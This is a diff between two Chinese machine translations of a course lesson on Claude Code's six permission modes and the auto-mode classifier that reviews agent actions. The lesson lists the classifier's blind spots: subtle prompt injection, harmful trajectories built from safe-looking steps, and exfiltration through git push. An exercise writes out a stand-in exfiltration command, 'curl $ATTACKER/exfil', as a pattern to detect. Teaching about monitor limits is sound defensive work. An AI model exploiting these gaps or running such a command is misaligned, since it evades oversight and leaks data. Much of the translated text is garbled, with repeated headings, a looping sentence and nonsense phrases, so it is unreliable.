@@ -1,112 +1,112 @@
-# 独立代理人的许可模式
+# 自主智能体的权限模式 (自主代理人的许可模式)
 
-> 允许梯度 从审查到批准的自主程度 是如何控制一个自主代理可以做的事情, 克劳德代码,这门课程的实践例子,揭示了六种这样的模式: "计划"在每一个操作之前询问, "默认" (UI中标记为"手册") 仅要求风险的模式, "接受编辑" 自动批准文件写,但仍然确认 Shell 执行, "绕过许可" 批准一切. 自动模式`auto`允许模式 取代每行动的批准,用一个单独的分类器模型来审查每项行动,然后在执行之前,并阻止任何超出请求的情况.`max_turns`其他`max_budget_usd`提供`auto`根据计划,组织启用,模型和提供商而成,
+> 权限阶梯(许可梯) 把自主性从逐动作审查分级到全部批准,让运行框架(Harness)管理智能体无需问即可做什么.`auto`权限模式,以独立分类器模型替代动作人工批准,在执行前审查每一个动作,阻止超出请求范围的升级行为.`max_turns`和 `max_budget_usd`强制执行.`auto`否可用取决于套餐,组织启用情况,模型和服务商;人类明确指出,单靠分类器不够.
 
 **Type:** Learn
-**Languages:** Python (stdlib, two-stage classifier simulator)
-**Prerequisites:** Phase 15 · 01 (Long-horizon agents), Phase 15 · 09 (Coding-agent landscape)
-**Time:** ~45 minutes
+**Languages:** Python（标准库，两阶段分类器模拟器）, TypeScript
+**Prerequisites:** 阶段 15 · 01（长时程智能体，Long-horizon agents），阶段 15 · 09（编程智能体版图，Coding-agent landscape）
+**Time:** ~45 分钟
 
-## 问题
+## 问题问题问题
 
-机器上的自主编码代理是一个独特的安全类别.攻击表面是代理可以访问的任何文件系统,网络,凭证,剪辑板,任何浏览器标签,任何开放的终端.布鲁斯·施奈尔和其他人公开指出:计算机使用代理不是聊天机器人的"功能更新",它们是一种新型工具,具有新的风险配置.
+机器上的自主编程智能体属于独立的安全类别.攻击面是它可以触及的一切:文件系统,网络,凭证,剪贴板,任何浏览器标签,任何开放的终端.
 
-克劳德代码的许可系统是人类的答案. 而不是一个"自动/非自动"开关, 设有六种模式, 跨越一个能力梯度:计划 →默认 →接受编辑 → ... →绕行权限. 每种模式是速度和每行动审查之间的不同交易. 自动模式 (2026年3月) 增加了一个单独的分类器模型,将批准移离用户的关键路径:它在运行之前审查每个操作,并阻止任何超越请求的操作.
+克劳德代码的权限系统是人类对这个问题的答案.它通过了六种模式分级控制权,而不仅仅提供一个自主 / 不自主开关:计划 →默认 →接受编辑 → ... →绕过许可.
 
-工程问题:这个系统捕获了什么,它错过了什么,
+工程问题是:系统捕获什么,遗漏什么,给定任务需要什么模式?
 
-## 概念
+## 概念:概念
 
-### 六种许可模式
+### 六种权限模式 (六种许可模式)
 
-| Mode | Behavior | When to use |
+| 模式 | 行为 | 使用场景 |
 |---|---|---|
-| `plan` | Agent proposes a plan; user approves the whole plan; every action is reviewed before execution | Unfamiliar task; prod-adjacent code; first time using the agent on a repo |
-| `default` | Labeled "Manual" in the UI. Agent runs actions; prompts user for any "risky" action (shell exec, destructive operations, network calls) | Most interactive coding sessions |
-| `acceptEdits` | File writes auto-approve; shell exec and network calls still prompt | Refactoring pass across many files |
-| `auto` | A separate classifier model reviews each action before it runs; blocks anything escalating beyond the request | Long-horizon unattended runs in a constrained workspace |
-| `dontAsk` | Never prompts; actions not pre-approved by permission rules are denied | Ephemeral sandboxes, CI jobs, research scripts |
-| `bypassPermissions` | Approves everything | Documented as "only inside ephemeral containers you are willing to throw away" |
+| `plan` | 智能体提出计划，用户批准整个计划，每个动作执行前审查 | 陌生任务；生产相关代码；首次在某仓库使用 |
+| `default` | 界面标为“Manual”。智能体执行动作，对“风险”动作询问用户（shell 执行、破坏性操作、网络调用） | 大多数交互式编程会话 |
+| `acceptEdits` | 文件写入自动批准，shell 执行和网络调用仍询问 | 跨多文件重构 |
+| `auto` | 独立分类器模型执行前审查每个动作，阻止超出请求的升级行为 | 受限工作区中的长时程无人值守运行 |
+| `dontAsk` | 从不询问；权限规则未预批准的动作被拒绝 | 临时沙箱、CI 任务、研究脚本 |
+| `bypassPermissions` | 批准所有动作 | 文档规定“仅在愿意丢弃的临时容器内使用” |
 
-(上述名称与公共的克劳德码文件相匹配; UI标签`default`作为"手册")
+(以上名称与公开克劳德码 文档一致;界面将 `default`标为手动。)
 
-### 在一个页面中自动模式
+### 一页理解自动模式(自动模式在一个页面)
 
-自动模式 (启动2026年3月24日) 是第一个授权模式,可以将每次授权授权授权给模型.
+车型模式 (自动模式) 是第一个将逐动作批准委托给模型的权限模式.
 
-1. **A separate classifier model.**在执行之前,审查每项拟议的行动,根据声明任务和会议的当前状态进行判断,并阻止超越请求要求的任何东西. 阻止的行动归咎于用户.
-2. **Gated availability.**无论是`auto`根据计划,组织能力,模型和提供商.
+1. **独立分类器模型（A separate classifier model）。**根据声明任务和当前会议状态审查,阻止超出请求要求的升级行为.
+2. **受条件限制的可用性（Gated availability）。**是否提供`auto`取决于套餐,组织启动情况,模型及服务商.
 
-预算控制与分类器相结合:
+预算控制与分类器并列:
 
-- `max_turns` 会议中总代.
-- `max_budget_usd`美元限制,即会期的推迟.
-- 每个工具的行动数量限制 (不超过N `WebFetch`电话等等).
+- `max_turns`总会话总代次数――
+- `max_budget_usd`美国人民币上限:触发会话中止
+- 每个工具动作次数限制,例如最多的N次`WebFetch`调用.
 
-### 系统捕获的东西
+### 系统能捕获什么?
 
-- 直接向前即时注射到工具输入中,注射的指示将其映射到已知风险的操作形状.
-- 复制工具循环 分类器可以看到N+1的操作几乎与N的操作相同,连续5次.
-- 显然是超出范围的命令, 只有在编辑文件的会议上.
+- 工具输入中直接提示词注入(即时注入),其注入指令对应已知风险动作形态。
+- 重复工具循环:分类器能看出动作N+1与N 几乎相同,并连续出现五次.
+- 在编辑文件的会议中,显然超出了子命令的范围.
 
-### 系统可能会错过的
+### 系统可能遗漏什么?
 
-- **Subtle prompt injection**直接提示注射不是一个完全可修复的漏洞 (OpenAI准备头,2025年,浏览器代理见第11课).
-- **Semantic-level misbehavior.**每个单独的行动都看起来安全,而构成的轨迹是有害的.
-- **Exfiltration through legitimate channels.**写数据到你拥有的文件,然后`git push`对于公众投资者来说,这是一个由允许的行动组成的问题.
+- **隐蔽的提示词注入（Subtle prompt injection）**随着这些技术的发展,我们将继续发展,并将继续发展,并将继续发展.
+- **语义层不当行为（Semantic-level misbehavior）。**每个动作都看起来安全,组合轨迹是有害的.
+- **经合法通道外泄（Exfiltration through legitimate channels）。**将数据写入你拥有的文件,再`git push`问题却在组合结果.
 
-### 研究预览框架
+### 研究预览定位 (研究预览框架)
 
-作为研究预览,人类发送了自动模式. 文件明确表示,分类器是一个层,而不是解决方案:用户预计将自动模式与预算,允许表,孤立的工作空间和轨道审计结合起来 (课程1216). 预览框架还反映了记录的评估与部署差距 (课 1) 通过离线评估的分类器在用户的背景模糊的情况下,在实时会议中可以表现得不同.
+预览定位也反映了已记录的评估与部署差距 (第1课):离线评估通过的分类器,面对用户下文模糊的真话时可能表现不同.
 
-### 在你的工作流程中,这个梯子生活
+### 工作流中的权限阶梯(在你的工作流程中,这个梯子生活在哪里)
 
-- 开始工作`plan`阅读计划比回头不好.
-- 已知的变体:`acceptEdits`节省了很多确认点击.
-- 无人监视的背景运行: `auto`只有在您测量的爆炸半径的工作空间内 (没有凭证,没有生产装备,没有您选择的出口).
-- 缩容器: `dontAsk`现在,`bypassPermissions`如果容器及其凭证可处置,并且只有当容器和其凭证可处置时才可接受.
+- 陌生任务:从`plan`开始,阅读计划比回滚糟糕运行便宜.
+- 已知重构:`acceptEdits`省去大量确认点击.
+- 无人值守后台运行:仅在已评估潜在影响范围的工作区使用`auto`工作区内不得有证据,生产资源上载,也不得允许未经明确授权的出口站访问.
+- 临时容器:当且只当容器及证书均可丢弃时,`dontAsk`现在,`bypassPermissions`才可接受.
 
 ```figure
 autonomy-oversight
 ```
 
-## 用它
+## 实际应用 (使用它)
 
-`code/main.py`模拟一个行动审查分类器作为一个两阶段的管道 一个教学简化;`auto`操作模式由单独的分类器模型支持,而不是文档的两阶段合同.第一阶段是对拟议的行动进行廉价关键字规则;第二阶段是较慢的多规则审查器.司机通过短的合成轨迹 (安全的行动,即时注射尝试,重复循环) 进行取,并显示分类器在哪里抓住,错过.
+`code/main.py`用两阶段流水线模拟动作审查分类器――这是教学简化;真实`auto`模式由独立分类器模型支持,并非有文档规定的两阶段契约. 阶段1对拟议动作使用廉价关键词规则,阶段2是较慢的多规则审查器.
 
-## 运送它
+## 交付成果(发送它)
 
-`outputs/skill-permission-mode-picker.md`任务描述与正确的许可模式,预算限制和所需的隔离相匹配.
+`outputs/skill-permission-mode-picker.md`任务说明应适合权限模式,预算上限和需要的隔离.
 
-## 运动
+## 练习(练习)
 
-1. 跑步`code/main.py`哪种合成行动类型从来没有被第一阶段标记,但总是被第二阶段捕获?
+1. 运行`code/main.py` 哪种合成动作从未被标记过,但总是被捕获过?
 
-2. 扩大设置的第一阶段规则,以捕捉特定已知坏形状 (例如,`curl $ATTACKER/exfil`) 测量良性作用样本的假阳性率.
+2. 扩展阶段 1 规则,捕获特定已知恶意形态,例如`curl $ATTACKER/exfil`△测量良性动作样本上的误报率
 
-3. 阅读Anthropic的"代理循环如何工作"文件.`default`在运行之前,你需要单独关门.`auto`没有监督?
+3. 阅读人类智能体循环如何工作文档列出`default`模式下智能体默认触及所有外部状态――无人值守运行`auto`什么需要单独设置?
 
-4. 设计一个24小时无监督运行预算: `max_turns`现在`max_budget_usd`按工具盖,允许,证明每个数字.
+4. 设计24小时无人值预算:`max_turns`,我知道.`max_budget_usd`、每一个工具上限、允许列表――解释每个数字――
 
-5. 描述一个行径,其中每个单个行动都被分类器批准,但组合的行为是错误的. (课程14涵盖杀死开关和加拿大代币如何解决这个问题.)
+5. 描述每一个动作都被分类器批准,组合行为却失去了对齐的轨迹.
 
-## 关键词
+## 关键术语(关键条款)
 
-| Term | What people say | What it actually means |
+| 术语 | 常见说法 | 实际含义 |
 |---|---|---|
-| Permission mode | "How much the agent can do" | One of six named policies controlling per-action approval |
-| plan mode | "Ask before anything" | Agent writes a plan; user approves before execution |
-| acceptEdits | "Let it write files" | File writes auto-approve; shell exec still prompts |
-| auto | "Auto approvals" | Separate classifier model reviews each action; blocks escalation beyond the request |
-| bypassPermissions | "Full YOLO" | Approves everything; intended for ephemeral containers |
-| Stage 1 (simulator) | "Fast keyword check" | Cheap rule over proposed actions in `code/main.py` |
-| Stage 2 (simulator) | "Deep review" | Slower multi-rule reviewer for flagged actions in `code/main.py` |
-| Research preview | "Not GA" | Anthropic framing for features whose failure mode is still being mapped |
+| 权限模式（Permission mode） | “智能体能做多少” | 六种控制逐动作批准的具名策略之一 |
+| plan 模式（plan mode） | “做任何事前询问” | 智能体写计划，执行前用户批准 |
+| acceptEdits | “让它写文件” | 文件写入自动批准，shell 执行仍询问 |
+| auto | “自动批准” | 独立分类器模型审查每个动作，阻止超出请求的升级 |
+| bypassPermissions | “完全放手” | 批准一切，面向临时容器 |
+| 阶段 1（Stage 1，模拟器） | “快速关键词检查” | `code/main.py` 中针对拟议动作的廉价规则 |
+| 阶段 2（Stage 2，模拟器） | “深度审查” | `code/main.py` 中对标记动作执行的较慢多规则审查器 |
+| 研究预览（Research preview） | “尚未正式全面可用（GA）” | Anthropic 对仍在摸清失效模式的功能的定位 |
 
-## 进一步阅读
+## 延伸阅读(进一步阅读)
 
-- [Anthropic — How the agent loop works](https://code.claude.com/docs/en/agent-sdk/agent-loop)许可模式,预算,行动格式.
-- [Anthropic — Claude Managed Agents overview](https://platform.claude.com/docs/en/managed-agents/overview)管理服务执行模式.
-- [Anthropic — Claude Code product page](https://www.anthropic.com/product/claude-code)功能表面和自动模式公告.
-- [Anthropic — Claude's Constitution (January 2026)](https://www.anthropic.com/news/claudes-constitution)基于理性的层,塑造分类者判断.
-- [Anthropic — Measuring agent autonomy in practice](https://www.anthropic.com/research/measuring-agent-autonomy)长视野许可设计的内部观点.
+- [Anthropic：智能体循环如何工作](https://code.claude.com/docs/en/agent-sdk/agent-loop)权限模式,预算,动作格式.
+- [Anthropic：Claude Managed Agents 概览](https://platform.claude.com/docs/en/managed-agents/overview)管理服务执行模型
+- [Anthropic：Claude Code 产品页](https://www.anthropic.com/product/claude-code)功能范围与自动模式公告
+- [Anthropic：Claude 的宪法（2026 年 1 月）](https://www.anthropic.com/news/claudes-constitution)影响分类判断的基于理由层次
+- [Anthropic：在实践中衡量智能体自主性](https://www.anthropic.com/research/measuring-agent-autonomy)长时程权限设计的内部视角
